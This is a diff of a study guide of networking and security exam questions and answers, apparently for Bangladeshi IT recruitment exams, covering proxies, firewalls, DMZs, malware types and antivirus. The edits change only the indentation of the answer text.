-      4. The reply comes back to the proxy, which caches it and passes it on.
+   The four steps
+     1. The client sends its request to the proxy instead of the server.
+     2. The proxy checks its CACHE. If the page is there and still fresh,
+        it answers immediately and the request never leaves the network.
+     3. Otherwise the proxy forwards the request in its OWN name.
+     4. The reply comes back to the proxy, which caches it and passes it on.
 
-    What it is used for
-      Caching (speed, saved bandwidth)  |  content filtering and access control
-      Anonymity (hides the client IP)   |  logging and monitoring
-      Load balancing (reverse proxy)    |  bypassing geographic restrictions
+   What it is used for
+     Caching (speed, saved bandwidth)  |  content filtering and access control
+     Anonymity (hides the client IP)   |  logging and monitoring
+     Load balancing (reverse proxy)    |  bypassing geographic restrictions
 
-    Forward proxy = sits in front of the CLIENTS (an office gateway).
-    Reverse proxy = sits in front of the SERVERS (nginx, a load balancer).
-    ```
+   Forward proxy = sits in front of the CLIENTS (an office gateway).
+   Reverse proxy = sits in front of the SERVERS (nginx, a load balancer).
+   ```
 
-    Types of proxy
-    - Forward proxy — sits in front of CLIENTS, used by an organisation to control and monitor outbound internet access. This is the usual meaning.
-    - Reverse proxy — sits in front of SERVERS, receiving requests from the internet on their behalf. Used for load balancing, SSL termination and hiding the real servers. Nginx and HAProxy are examples.
-    - Transparent proxy — intercepts traffic without client configuration; the user does not know it is there.
-    - Anonymous proxy — hides the client's IP from the destination.
+   Types of proxy
+   - Forward proxy — sits in front of CLIENTS, used by an organisation to control and monitor outbound internet access. This is the usual meaning.
+   - Reverse proxy — sits in front of SERVERS, receiving requests from the internet on their behalf. Used for load balancing, SSL termination and hiding the real servers. Nginx and HAProxy are examples.
+   - Transparent proxy — intercepts traffic without client configuration; the user does not know it is there.
+   - Anonymous proxy — hides the client's IP from the destination.
 
-    Functions and benefits
-    - Caching — frequently requested pages are stored locally, so repeat requests are served instantly. This saves bandwidth and speeds up browsing.
-    - Content filtering — blocks prohibited websites and categories, enforcing organisational policy.
-    - Anonymity — the destination sees only the proxy's IP address, not the client's.
-    - Access control and logging — records who accessed what and when, for audit and investigation.
-    - Bandwidth control — rate limiting per user or per site.
-    - Security — can scan content for malware before it reaches the client, and hides the internal network structure.
-    - Bypass geographic restriction — a proxy in another country makes the request appear to originate there.
+   Functions and benefits
+   - Caching — frequently requested pages are stored locally, so repeat requests are served instantly. This saves bandwidth and speeds up browsing.
+   - Content filtering — blocks prohibited websites and categories, enforcing organisational policy.
+   - Anonymity — the destination sees only the proxy's IP address, not the client's.
+   - Access control and logging — records who accessed what and when, for audit and investigation.
+   - Bandwidth control — rate limiting per user or per site.
+   - Security — can scan content for malware before it reaches the client, and hides the internal network structure.
+   - Bypass geographic restriction — a proxy in another country makes the request appear to originate there.
 
-    Limitations
-    - It is a single point of failure and a potential bottleneck.
-    - A malicious or compromised proxy can read all unencrypted traffic passing through it.
-    - It adds latency, and HTTPS inspection requires installing the proxy's certificate on every client, which itself has privacy implications.
+   Limitations
+   - It is a single point of failure and a potential bottleneck.
+   - A malicious or compromised proxy can read all unencrypted traffic passing through it.
+   - It adds latency, and HTTPS inspection requires installing the proxy's certificate on every client, which itself has privacy implications.
 
    What a proxy does
    ![A proxy server standing between the clients and the internet, making requests on their behalf and returning the responses](images/proxy-server-gfg.webp)
@@ -2995,87 +2995,87 @@ Answer: A proxy server is an intermediary that sits between a client and a desti
 
 Answer:
 
-    (a) Firewall
-    - A security device that monitors and filters network traffic between a trusted internal network and an untrusted external one, permitting or blocking packets according to a configured rule set.
+   (a) Firewall
+   - A security device that monitors and filters network traffic between a trusted internal network and an untrusted external one, permitting or blocking packets according to a configured rule set.
 
-    (b) How it works
-    - Step 1 — Inspect. Every packet crossing the boundary is examined: source and destination IP, source and destination port, protocol, and (in a stateful firewall) which connection it belongs to.
-    - Step 2 — Match against rules. The rule table is checked from top to bottom. Each rule specifies source, destination, service and an action of ALLOW or DENY.
-    - Step 3 — Apply the first matching rule. Processing stops at the first match.
-    - Step 4 — Default deny. If no rule matches, the implicit final rule blocks the packet. This is the central principle: anything not explicitly permitted is refused.
-    - Step 5 — Track state. A stateful firewall records the connection in a state table, so the return packets of an approved session are recognised and allowed automatically.
-    - Step 6 — Log. The decision is recorded for audit and investigation.
+   (b) How it works
+   - Step 1 — Inspect. Every packet crossing the boundary is examined: source and destination IP, source and destination port, protocol, and (in a stateful firewall) which connection it belongs to.
+   - Step 2 — Match against rules. The rule table is checked from top to bottom. Each rule specifies source, destination, service and an action of ALLOW or DENY.
+   - Step 3 — Apply the first matching rule. Processing stops at the first match.
+   - Step 4 — Default deny. If no rule matches, the implicit final rule blocks the packet. This is the central principle: anything not explicitly permitted is refused.
+   - Step 5 — Track state. A stateful firewall records the connection in a state table, so the return packets of an approved session are recognised and allowed automatically.
+   - Step 6 — Log. The decision is recorded for audit and investigation.
 
-    Example rule table
+   Example rule table
 
-    | # | Source | Destination | Service | Action |
-    |---|---|---|---|---|
-    | 1 | Internet | DMZ web server | HTTPS 443 | ALLOW |
-    | 2 | Internal LAN | Internet | HTTP, HTTPS | ALLOW |
-    | 3 | Internet | Internal LAN | any | DENY |
-    | 4 | any | any | any | DENY (implicit) |
+   | # | Source | Destination | Service | Action |
+   |---|---|---|---|---|
+   | 1 | Internet | DMZ web server | HTTPS 443 | ALLOW |
+   | 2 | Internal LAN | Internet | HTTP, HTTPS | ALLOW |
+   | 3 | Internet | Internal LAN | any | DENY |
+   | 4 | any | any | any | DENY (implicit) |
 
-    (c) Where the firewall is placed
-    ```
-                              INTERNET
-                                  |
-                          +---------------+
-                          |    Router     |
-                          +---------------+
-                                  |
-       ===================================================
-       ||              F I R E W A L L                  ||  <- placed HERE:
-       ===================================================     the single point
-                 |                        |                    where the trusted
-        +------------------+              |                    LAN meets the
-        |      D M Z       |              |                    untrusted internet
-        | Web  Mail  DNS   |              |
-        +------------------+              |
-                                  +---------------+
-                                  |  Core Switch  |
-                                  +---------------+
-                           /        |        |        \
-                        PC-1      PC-2    Printer   File server
-                               (internal LAN)
+   (c) Where the firewall is placed
+   ```
+                             INTERNET
+                                 |
+                         +---------------+
+                         |    Router     |
+                         +---------------+
+                                 |
+      ===================================================
+      ||              F I R E W A L L                  ||  <- placed HERE:
+      ===================================================     the single point
+                |                        |                    where the trusted
+       +------------------+              |                    LAN meets the
+       |      D M Z       |              |                    untrusted internet
+       | Web  Mail  DNS   |              |
+       +------------------+              |
+                                 +---------------+
+                                 |  Core Switch  |
+                                 +---------------+
+                          /        |        |        \
+                       PC-1      PC-2    Printer   File server
+                              (internal LAN)
 
-    Why there: a firewall only works if it is the ONLY path between the two
-    zones. A second, unfiltered link into the LAN - a spare modem, a rogue
-    Wi-Fi access point - defeats it completely.
-    ```
-    - The firewall must be the single choke point between the internal network and the internet. If any path bypasses it, the whole control is void.
-    - Large networks also place internal firewalls between segments — for example separating the branch network from the core banking network — so a breach in one zone cannot spread.
+   Why there: a firewall only works if it is the ONLY path between the two
+   zones. A second, unfiltered link into the LAN - a spare modem, a rogue
+   Wi-Fi access point - defeats it completely.
+   ```
+   - The firewall must be the single choke point between the internal network and the internet. If any path bypasses it, the whole control is void.
+   - Large networks also place internal firewalls between segments — for example separating the branch network from the core banking network — so a breach in one zone cannot spread.
 
 21. **What is Stateful and Stateless Firewall?** *[Dutch Bangla Bank Assistant Network/Hardware Engineer 2019 compact it 1159 (ET: BUET)]*
 
 Answer:
 
-    Stateless firewall
-    - Examines each packet in isolation, with no memory of anything that came before.
-    - Decisions are made purely on static header values: source IP, destination IP, ports, protocol.
-    - It does not know whether a packet belongs to an existing conversation.
-    - Return traffic must be permitted by an explicit manual rule, which forces administrators to open wide ranges and weakens security.
+   Stateless firewall
+   - Examines each packet in isolation, with no memory of anything that came before.
+   - Decisions are made purely on static header values: source IP, destination IP, ports, protocol.
+   - It does not know whether a packet belongs to an existing conversation.
+   - Return traffic must be permitted by an explicit manual rule, which forces administrators to open wide ranges and weakens security.
 
-    Stateful firewall
-    - Maintains a state table recording every active connection — source, destination, ports, sequence numbers and connection state.
-    - When a packet arrives it is checked against this table. If it belongs to an established, approved session, it is allowed without re-evaluating the whole rule set.
-    - Only the FIRST packet of a new connection is tested against the rules; the rest are matched by state.
+   Stateful firewall
+   - Maintains a state table recording every active connection — source, destination, ports, sequence numbers and connection state.
+   - When a packet arrives it is checked against this table. If it belongs to an established, approved session, it is allowed without re-evaluating the whole rule set.
+   - Only the FIRST packet of a new connection is tested against the rules; the rest are matched by state.
 
-    | Point | Stateless | Stateful |
-    |---|---|---|
-    | Connection tracking | None | Full state table |
-    | Return traffic | Needs a manual rule | Allowed automatically |
-    | Speed | Faster, lower memory | Slower, uses memory for the table |
-    | Security | Weaker | Much stronger |
-    | Detects out-of-state packets | No | Yes — an ACK with no matching SYN is dropped |
-    | Protection against spoofing and some DoS | Poor | Good |
-    | Rule complexity | High — rules for both directions | Lower — one rule covers the session |
-    | Typical use | Router ACLs, very high-throughput filtering | Standard enterprise firewalls |
+   | Point | Stateless | Stateful |
+   |---|---|---|
+   | Connection tracking | None | Full state table |
+   | Return traffic | Needs a manual rule | Allowed automatically |
+   | Speed | Faster, lower memory | Slower, uses memory for the table |
+   | Security | Weaker | Much stronger |
+   | Detects out-of-state packets | No | Yes — an ACK with no matching SYN is dropped |
+   | Protection against spoofing and some DoS | Poor | Good |
+   | Rule complexity | High — rules for both directions | Lower — one rule covers the session |
+   | Typical use | Router ACLs, very high-throughput filtering | Standard enterprise firewalls |
 
-    Example showing the difference
-    - A user browses a website. The stateful firewall sees the outbound request, records the session, and automatically allows the reply.
-    - A stateless firewall has no record, so the administrator must permit all inbound traffic on high ports (1024-65535) — a huge and unnecessary exposure.
+   Example showing the difference
+   - A user browses a website. The stateful firewall sees the outbound request, records the session, and automatically allows the reply.
+   - A stateless firewall has no record, so the administrator must permit all inbound traffic on high ports (1024-65535) — a huge and unnecessary exposure.
 
-    - Practically all modern firewalls are stateful. Stateless filtering survives only as router ACLs where raw speed matters more than inspection depth.
+   - Practically all modern firewalls are stateful. Stateless filtering survives only as router ACLs where raw speed matters more than inspection depth.
 
    Stateful or stateless
    ![A firewall examining traffic crossing the network boundary against its rules](images/firewall-gfg.webp)
@@ -3086,34 +3086,34 @@ Answer:
 
 Answer: A DMZ (Demilitarized Zone) is a separate network segment placed between the untrusted internet and the trusted internal network. It hosts the servers that must be reachable from outside, keeping them isolated from internal systems.
 
-    The name comes from the military idea of a neutral buffer zone between two opposing forces.
+   The name comes from the military idea of a neutral buffer zone between two opposing forces.
 
-    Trust levels
-    - Internet — untrusted
-    - DMZ — semi-trusted
-    - Internal LAN — trusted
+   Trust levels
+   - Internet — untrusted
+   - DMZ — semi-trusted
+   - Internal LAN — trusted
 
-    Figure — dual-firewall DMZ (screened subnet)
-    ![A dual-firewall DMZ architecture: the untrusted internet, an external firewall, the semi-trusted DMZ containing the web, mail and DNS servers, an internal firewall, and the trusted internal LAN behind it](images/dmz-architecture.png)
+   Figure — dual-firewall DMZ (screened subnet)
+   ![A dual-firewall DMZ architecture: the untrusted internet, an external firewall, the semi-trusted DMZ containing the web, mail and DNS servers, an internal firewall, and the trusted internal LAN behind it](images/dmz-architecture.png)
 
-    *A DMZ is a small network placed **between** the internet and the private LAN. The servers the public must reach live there, so that breaking into one of them still leaves the attacker outside the LAN. (Diagram: GeeksforGeeks, "What is DMZ (Demilitarized Zone)?".)*
+   *A DMZ is a small network placed **between** the internet and the private LAN. The servers the public must reach live there, so that breaking into one of them still leaves the attacker outside the LAN. (Diagram: GeeksforGeeks, "What is DMZ (Demilitarized Zone)?".)*
 
-    What goes in the DMZ
-    - Web server, mail server, DNS server, FTP server, reverse proxy, VoIP gateway — anything that must accept connections from the internet.
+   What goes in the DMZ
+   - Web server, mail server, DNS server, FTP server, reverse proxy, VoIP gateway — anything that must accept connections from the internet.
 
-    What NEVER goes in the DMZ
-    - Databases, domain controllers, file servers, and any system holding sensitive internal data.
+   What NEVER goes in the DMZ
+   - Databases, domain controllers, file servers, and any system holding sensitive internal data.
 
-    Purpose and benefit
-    - Public servers are the most exposed and therefore the most likely to be compromised.
-    - If an attacker takes over the web server, they land in the DMZ — and the internal firewall stands between them and the core network.
-    - Without a DMZ, that same compromise would put the attacker directly on the LAN alongside the database.
+   Purpose and benefit
+   - Public servers are the most exposed and therefore the most likely to be compromised.
+   - If an attacker takes over the web server, they land in the DMZ — and the internal firewall stands between them and the core network.
+   - Without a DMZ, that same compromise would put the attacker directly on the LAN alongside the database.
 
-    Rule principles
-    - Internet → DMZ: allow only specific service ports.
-    - Internet → LAN: deny completely.
-    - DMZ → LAN: deny by default; permit only one narrowly defined path if the application genuinely requires it.
-    - LAN → DMZ and LAN → Internet: allowed under policy.
+   Rule principles
+   - Internet → DMZ: allow only specific service ports.
+   - Internet → LAN: deny completely.
+   - DMZ → LAN: deny by default; permit only one narrowly defined path if the application genuinely requires it.
+   - LAN → DMZ and LAN → Internet: allowed under policy.
 
 ## Malware & Security Threats (21)
 
@@ -3269,33 +3269,33 @@ Answer: A Trojan horse is malware that DISGUISES itself as legitimate, useful so
 
 Answer:
 
-    (a) Worm
-    - A standalone malicious program that replicates itself and spreads across a network WITHOUT needing a host file or any user action.
-    - It finds reachable machines, exploits a vulnerability (typically an unpatched network service) and copies itself across.
-    - Effects: consumes bandwidth and system resources, often installs a backdoor or other payload.
-    - Examples: Morris Worm (1988), Blaster, Conficker, WannaCry's propagation component.
-    - Defence: prompt patching — worms depend on a specific known vulnerability.
+   (a) Worm
+   - A standalone malicious program that replicates itself and spreads across a network WITHOUT needing a host file or any user action.
+   - It finds reachable machines, exploits a vulnerability (typically an unpatched network service) and copies itself across.
+   - Effects: consumes bandwidth and system resources, often installs a backdoor or other payload.
+   - Examples: Morris Worm (1988), Blaster, Conficker, WannaCry's propagation component.
+   - Defence: prompt patching — worms depend on a specific known vulnerability.
 
-    (b) Botnet
-    - A network of compromised computers (called bots or zombies) under the remote control of an attacker through a command-and-control server.
-    - The owners are usually unaware their machines are part of it.
-    - Uses: launching DDoS attacks, sending spam, mining cryptocurrency, credential stuffing, and distributing further malware.
-    - Modern botnets increasingly recruit poorly secured IoT devices — the Mirai botnet used cameras and routers with default passwords.
-    - Defence: patching, changing default credentials, egress filtering, and monitoring for outbound C2 traffic.
+   (b) Botnet
+   - A network of compromised computers (called bots or zombies) under the remote control of an attacker through a command-and-control server.
+   - The owners are usually unaware their machines are part of it.
+   - Uses: launching DDoS attacks, sending spam, mining cryptocurrency, credential stuffing, and distributing further malware.
+   - Modern botnets increasingly recruit poorly secured IoT devices — the Mirai botnet used cameras and routers with default passwords.
+   - Defence: patching, changing default credentials, egress filtering, and monitoring for outbound C2 traffic.
 
-    (c) Ransomware
-    - Malware that encrypts the victim's files and demands payment, usually in cryptocurrency, for the decryption key.
-    - Spread: phishing attachments, unpatched vulnerabilities, compromised RDP with weak passwords.
-    - Double extortion is now standard — data is stolen before encryption, so the attacker can threaten publication even if backups exist.
-    - Examples: WannaCry, Ryuk, LockBit, CryptoLocker.
-    - Defence: offline and immutable backups with tested restores, patching, EDR, network segmentation, least privilege.
+   (c) Ransomware
+   - Malware that encrypts the victim's files and demands payment, usually in cryptocurrency, for the decryption key.
+   - Spread: phishing attachments, unpatched vulnerabilities, compromised RDP with weak passwords.
+   - Double extortion is now standard — data is stolen before encryption, so the attacker can threaten publication even if backups exist.
+   - Examples: WannaCry, Ryuk, LockBit, CryptoLocker.
+   - Defence: offline and immutable backups with tested restores, patching, EDR, network segmentation, least privilege.
 
-    (d) Trojan horse
-    - Malware disguised as legitimate software, which the user installs voluntarily.
-    - Does not self-replicate; relies entirely on deception.
-    - Payload: backdoor access, credential theft, keylogging, downloading more malware.
-    - Examples: Zeus and Emotet (banking Trojans), various Remote Access Trojans.
-    - Defence: official download sources only, no pirated software, updated antivirus, and user awareness.
+   (d) Trojan horse
+   - Malware disguised as legitimate software, which the user installs voluntarily.
+   - Does not self-replicate; relies entirely on deception.
+   - Payload: backdoor access, credential theft, keylogging, downloading more malware.
+   - Examples: Zeus and Emotet (banking Trojans), various Remote Access Trojans.
+   - Defence: official download sources only, no pirated software, updated antivirus, and user awareness.
 
    Four kinds at once
    ![The types of malware, including virus, worm, trojan, ransomware, spyware and botnet, with their distinguishing behaviour](images/malware-types-gfg.webp)
@@ -3423,37 +3423,37 @@ Answer: The described behaviour — self-copying to neighbouring computers on th
 | Spreads by itself? | no, needs the file to be run | **yes**, over the network | **no, the user must run it** |
 | Main technique | infection | exploitation of a vulnerability | **deception** |
 
-    Common types of Trojan
-    - **Backdoor Trojan** (remote access, a RAT), **banking Trojan** (Zeus, Emotet), **downloader**, **spy / keylogger**, **rootkit Trojan**, **fake antivirus (scareware)**.
+   Common types of Trojan
+   - **Backdoor Trojan** (remote access, a RAT), **banking Trojan** (Zeus, Emotet), **downloader**, **spy / keylogger**, **rootkit Trojan**, **fake antivirus (scareware)**.
 
-    Points to note
-    - This is why **user awareness is the primary defence** against Trojans. A firewall and antivirus help, but the attack succeeds at the moment a person chooses to run the file — install only from official sources, and never from a cracked-software site.
-    - If the question wants only **one** characteristic, say: *it pretends to be legitimate software and relies on the user running it, and it cannot replicate itself.*
+   Points to note
+   - This is why **user awareness is the primary defence** against Trojans. A firewall and antivirus help, but the attack succeeds at the moment a person chooses to run the file — install only from official sources, and never from a cracked-software site.
+   - If the question wants only **one** characteristic, say: *it pretends to be legitimate software and relies on the user running it, and it cannot replicate itself.*
 
 13. **Malware বলতে কী বুঝানো হয়? উদাহরণসহ সংক্ষেপে বর্ণনা করুন।** *[41th BCS 2021 compact it 883 (ET: N/A)]*
 
 Answer: Malware (malicious software) is any program or code deliberately written to damage, disrupt or gain unauthorised access to a computer system, network or data.
 
-    Types with examples
+   Types with examples
 
-    | Type | Description | Example |
-    |---|---|---|
-    | Virus | Attaches to a host file, replicates when that file runs | CIH, Melissa |
-    | Worm | Standalone, spreads across networks by itself | Conficker, Blaster |
-    | Trojan horse | Disguised as legitimate software; does not self-replicate | Zeus, Emotet |
-    | Ransomware | Encrypts data and demands payment | WannaCry, LockBit |
-    | Spyware | Secretly monitors activity and steals information | Keyloggers, Pegasus |
-    | Adware | Displays unwanted advertisements, often bundled with free software | Various browser toolbars |
-    | Rootkit | Hides itself and maintains privileged access | TDL4, LoJax |
-    | Botnet malware | Turns the machine into a remotely controlled bot | Mirai |
-    | Keylogger | Records every keystroke including passwords | — |
-    | Fileless malware | Runs in memory only, leaving no file to scan | PowerShell-based attacks |
+   | Type | Description | Example |
+   |---|---|---|
+   | Virus | Attaches to a host file, replicates when that file runs | CIH, Melissa |
+   | Worm | Standalone, spreads across networks by itself | Conficker, Blaster |
+   | Trojan horse | Disguised as legitimate software; does not self-replicate | Zeus, Emotet |
+   | Ransomware | Encrypts data and demands payment | WannaCry, LockBit |
+   | Spyware | Secretly monitors activity and steals information | Keyloggers, Pegasus |
+   | Adware | Displays unwanted advertisements, often bundled with free software | Various browser toolbars |
+   | Rootkit | Hides itself and maintains privileged access | TDL4, LoJax |
+   | Botnet malware | Turns the machine into a remotely controlled bot | Mirai |
+   | Keylogger | Records every keystroke including passwords | — |
+   | Fileless malware | Runs in memory only, leaving no file to scan | PowerShell-based attacks |
 
-    How malware spreads
-    - Phishing email attachments, malicious links and downloads, pirated and cracked software, infected USB drives, drive-by downloads from compromised websites, and exploitation of unpatched vulnerabilities.
+   How malware spreads
+   - Phishing email attachments, malicious links and downloads, pirated and cracked software, infected USB drives, drive-by downloads from compromised websites, and exploitation of unpatched vulnerabilities.
 
-    Protection
-    - Updated antivirus and EDR, prompt patching, firewall, email filtering, avoiding pirated software, scanning removable media, least privilege, regular offline backups, and user awareness training.
+   Protection
+   - Updated antivirus and EDR, prompt patching, firewall, email filtering, avoiding pirated software, scanning removable media, least privilege, regular offline backups, and user awareness training.
 
    ম্যালওয়্যারের প্রকারভেদ
    ![The main malware types: virus, worm, trojan horse, ransomware, spyware, adware, rootkit and botnet](images/malware-types-gfg.webp)
@@ -3464,27 +3464,27 @@ Answer: Malware (malicious software) is any program or code deliberately written
 
 Answer: A computer virus is built from three functional components.
 
-    (a) Infection mechanism (infection vector)
-    - The part that finds new targets and inserts a copy of the virus into them.
-    - It searches for suitable host files — executables, documents with macros, or the boot sector — and attaches the viral code, usually modifying the entry point so the virus runs first.
-    - This is the only component every virus MUST have; it is what makes it a virus rather than any other malware.
+   (a) Infection mechanism (infection vector)
+   - The part that finds new targets and inserts a copy of the virus into them.
+   - It searches for suitable host files — executables, documents with macros, or the boot sector — and attaches the viral code, usually modifying the entry point so the virus runs first.
+   - This is the only component every virus MUST have; it is what makes it a virus rather than any other malware.
 
-    (b) Trigger (logic bomb)
-    - The condition that decides WHEN the payload activates.
-    - It may be a date (the Michelangelo virus activated on 6 March), a number of executions, the presence of a particular file, or a user action.
-    - Until the trigger fires, the virus only spreads quietly, which maximises how far it travels before being noticed.
+   (b) Trigger (logic bomb)
+   - The condition that decides WHEN the payload activates.
+   - It may be a date (the Michelangelo virus activated on 6 March), a number of executions, the presence of a particular file, or a user action.
+   - Until the trigger fires, the virus only spreads quietly, which maximises how far it travels before being noticed.
 
-    (c) Payload
-    - The actual damaging action: deleting or corrupting files, encrypting data, stealing information, displaying messages, opening a backdoor, or degrading performance.
-    - The payload is OPTIONAL — some viruses only replicate and cause harm merely through resource consumption.
+   (c) Payload
+   - The actual damaging action: deleting or corrupting files, encrypting data, stealing information, displaying messages, opening a backdoor, or degrading performance.
+   - The payload is OPTIONAL — some viruses only replicate and cause harm merely through resource consumption.
 
-    Typical life cycle
-    ```
-    Dormant phase → Propagation phase → Triggering phase → Execution phase
-    ```
-    - Dormant: idle, waiting. Propagation: copying itself into other files. Triggering: the activation condition is met. Execution: the payload runs.
+   Typical life cycle
+   ```
+   Dormant phase → Propagation phase → Triggering phase → Execution phase
+   ```
+   - Dormant: idle, waiting. Propagation: copying itself into other files. Triggering: the activation condition is met. Execution: the payload runs.
 
-    - Some viruses add a fourth component, a concealment mechanism — encryption, polymorphism or stealth techniques — to evade antivirus detection.
+   - Some viruses add a fourth component, a concealment mechanism — encryption, polymorphism or stealth techniques — to evade antivirus detection.
 
 15. **দুটি এন্টিভাইরাস সফটওয়্যার এর নাম লিখ।** *[BPSC Ministry of Women and Children Affairs Computer Trainer 2021 compact it 945 (ET: N/A)]*
 
@@ -3505,45 +3505,45 @@ Answer: A computer virus is built from three functional components.
 | **Malwarebytes** | strong at cleaning an already-infected machine |
 | **Trend Micro**, **Sophos**, **F-Secure** | widely used in business |
 
-    How antivirus software actually works
-    - **Signature-based detection** — compares each file against a database of known malware fingerprints. Accurate for known threats, useless against new ones, and needs very frequent updates.
-    - **Heuristic analysis** — looks for suspicious **code patterns** rather than an exact match, so it can catch new variants of a known family.
-    - **Behavioural monitoring** — watches what a program actually **does** while running. A program that starts encrypting files in bulk is stopped, even if it has never been seen before. This is the main defence against zero-day malware.
-    - **Sandboxing** — runs a suspicious file in an isolated environment and observes it safely before letting it touch the real system.
-    - **Real-time (on-access) protection** — scans every file as it is opened, downloaded or executed, instead of only during a scheduled scan.
-    - **Cloud lookup** — checks a file's hash against a continuously updated cloud reputation database.
+   How antivirus software actually works
+   - **Signature-based detection** — compares each file against a database of known malware fingerprints. Accurate for known threats, useless against new ones, and needs very frequent updates.
+   - **Heuristic analysis** — looks for suspicious **code patterns** rather than an exact match, so it can catch new variants of a known family.
+   - **Behavioural monitoring** — watches what a program actually **does** while running. A program that starts encrypting files in bulk is stopped, even if it has never been seen before. This is the main defence against zero-day malware.
+   - **Sandboxing** — runs a suspicious file in an isolated environment and observes it safely before letting it touch the real system.
+   - **Real-time (on-access) protection** — scans every file as it is opened, downloaded or executed, instead of only during a scheduled scan.
+   - **Cloud lookup** — checks a file's hash against a continuously updated cloud reputation database.
 
-    The modern successor — EDR
-    - Business products are now called **EDR (Endpoint Detection and Response)**. Beyond blocking known malware they add **continuous recording** of endpoint activity, **threat hunting**, and **automated response** such as isolating an infected machine from the network.
+   The modern successor — EDR
+   - Business products are now called **EDR (Endpoint Detection and Response)**. Beyond blocking known malware they add **continuous recording** of endpoint activity, **threat hunting**, and **automated response** such as isolating an infected machine from the network.
 
-    Points to note
-    - No antivirus is sufficient on its own. It must sit alongside **patching, least privilege, backups and user awareness**.
-    - Never run two real-time antivirus products at once — they interfere with each other and can leave the machine less protected, not more.
+   Points to note
+   - No antivirus is sufficient on its own. It must sit alongside **patching, least privilege, backups and user awareness**.
+   - Never run two real-time antivirus products at once — they interfere with each other and can leave the machine less protected, not more.
 
 16. **কম্পিউটার ভাইরাস, ওয়ার্ম এবং ট্রোজান হর্স এর মধ্যে পার্থক্য লিখ।** *[PGCL Sub Assistant Engineer (CSE) 2021 compact it 947 (ET: BUET)]*
 
 Answer:
 
-    | Point | Virus | Worm | Trojan Horse |
-    |---|---|---|---|
-    | Self-replication | Yes, into other files | Yes, across the network | No |
-    | Host file needed | Yes | No — standalone | No — it IS the program |
-    | User action needed | Yes, must run the infected file | No, spreads automatically | Yes, user must install it |
-    | Spread speed | Slow | Very fast | Depends on how many people are tricked |
-    | Spread method | Infected files, USB, email attachment | Exploits network/OS vulnerabilities | Social engineering — disguised as useful software |
-    | Main damage | Corrupts or deletes files | Consumes bandwidth and resources; installs payload | Backdoor, credential theft, spying |
-    | Detection | Antivirus signature | Unusual network traffic | Behaviour monitoring |
-    | Examples | CIH, Melissa | Conficker, Blaster, Morris | Zeus, Emotet, fake antivirus |
+   | Point | Virus | Worm | Trojan Horse |
+   |---|---|---|---|
+   | Self-replication | Yes, into other files | Yes, across the network | No |
+   | Host file needed | Yes | No — standalone | No — it IS the program |
+   | User action needed | Yes, must run the infected file | No, spreads automatically | Yes, user must install it |
+   | Spread speed | Slow | Very fast | Depends on how many people are tricked |
+   | Spread method | Infected files, USB, email attachment | Exploits network/OS vulnerabilities | Social engineering — disguised as useful software |
+   | Main damage | Corrupts or deletes files | Consumes bandwidth and resources; installs payload | Backdoor, credential theft, spying |
+   | Detection | Antivirus signature | Unusual network traffic | Behaviour monitoring |
+   | Examples | CIH, Melissa | Conficker, Blaster, Morris | Zeus, Emotet, fake antivirus |
 
-    The single distinguishing question for each
-    - Virus — does it attach to another file and need that file to be run? Yes.
-    - Worm — does it copy itself to other machines with no human involved? Yes.
-    - Trojan — does it pretend to be something useful, and does it fail to spread on its own? Yes.
+   The single distinguishing question for each
+   - Virus — does it attach to another file and need that file to be run? Yes.
+   - Worm — does it copy itself to other machines with no human involved? Yes.
+   - Trojan — does it pretend to be something useful, and does it fail to spread on its own? Yes.
 
-    Practical consequence for defence
-    - Against viruses: antivirus and user caution with files.
-    - Against worms: patching, because they exploit specific known vulnerabilities.
-    - Against Trojans: user awareness and controlling what software may be installed.
+   Practical consequence for defence
+   - Against viruses: antivirus and user caution with files.
+   - Against worms: patching, because they exploit specific known vulnerabilities.
+   - Against Trojans: user awareness and controlling what software may be installed.
 
    তিনটির পার্থক্য
    ![Virus, worm and trojan shown among the malware types with their distinguishing behaviour](images/malware-types-gfg.webp)
@@ -3554,124 +3554,124 @@ Answer:
 
 Answer:
 
-    (a) Possible threats
+   (a) Possible threats
 
-    Malware threats
-    - Virus, worm, Trojan horse, ransomware, spyware, adware, rootkit, keylogger, botnet.
+   Malware threats
+   - Virus, worm, Trojan horse, ransomware, spyware, adware, rootkit, keylogger, botnet.
 
-    Network threats
-    - DoS and DDoS, Man-in-the-Middle, packet sniffing, ARP and DNS spoofing, session hijacking, unauthorised access.
+   Network threats
+   - DoS and DDoS, Man-in-the-Middle, packet sniffing, ARP and DNS spoofing, session hijacking, unauthorised access.
 
-    Application and web threats
-    - SQL injection, cross-site scripting, CSRF, buffer overflow, zero-day exploits.
+   Application and web threats
+   - SQL injection, cross-site scripting, CSRF, buffer overflow, zero-day exploits.
 
-    Human threats
-    - Phishing and social engineering, insider misuse, weak or shared passwords, careless handling of data.
+   Human threats
+   - Phishing and social engineering, insider misuse, weak or shared passwords, careless handling of data.
 
-    Physical threats
-    - Theft of equipment, unauthorised physical access, fire, flood, power failure, hardware failure.
+   Physical threats
+   - Theft of equipment, unauthorised physical access, fire, flood, power failure, hardware failure.
 
-    Data threats
-    - Data breach, data loss, unauthorised modification, accidental deletion.
+   Data threats
+   - Data breach, data loss, unauthorised modification, accidental deletion.
 
-    (b) How to provide security
+   (b) How to provide security
 
-    Technical controls
-    - Firewall and IPS at the network boundary and between segments.
-    - Antivirus / EDR on every endpoint, kept updated.
-    - Patch management — apply OS and application security updates promptly; unpatched systems are the most common entry point.
-    - Encryption of data at rest and in transit.
-    - Multi-factor authentication and strong password policy.
-    - Access control on the principle of least privilege, with regular access review.
-    - Network segmentation so a breach in one zone cannot spread.
-    - Email and web filtering.
-    - Regular backups, following the 3-2-1 rule with tested restores and at least one offline copy.
+   Technical controls
+   - Firewall and IPS at the network boundary and between segments.
+   - Antivirus / EDR on every endpoint, kept updated.
+   - Patch management — apply OS and application security updates promptly; unpatched systems are the most common entry point.
+   - Encryption of data at rest and in transit.
+   - Multi-factor authentication and strong password policy.
+   - Access control on the principle of least privilege, with regular access review.
+   - Network segmentation so a breach in one zone cannot spread.
+   - Email and web filtering.
+   - Regular backups, following the 3-2-1 rule with tested restores and at least one offline copy.
 
-    Physical controls
-    - Locked server rooms, biometric access, CCTV, UPS and generator, fire suppression, environmental monitoring.
+   Physical controls
+   - Locked server rooms, biometric access, CCTV, UPS and generator, fire suppression, environmental monitoring.
 
-    Administrative controls
-    - Written security policy, user awareness training, incident response plan, regular VAPT and audit, vendor security assessment, and a documented disaster recovery plan.
+   Administrative controls
+   - Written security policy, user awareness training, incident response plan, regular VAPT and audit, vendor security assessment, and a documented disaster recovery plan.
 
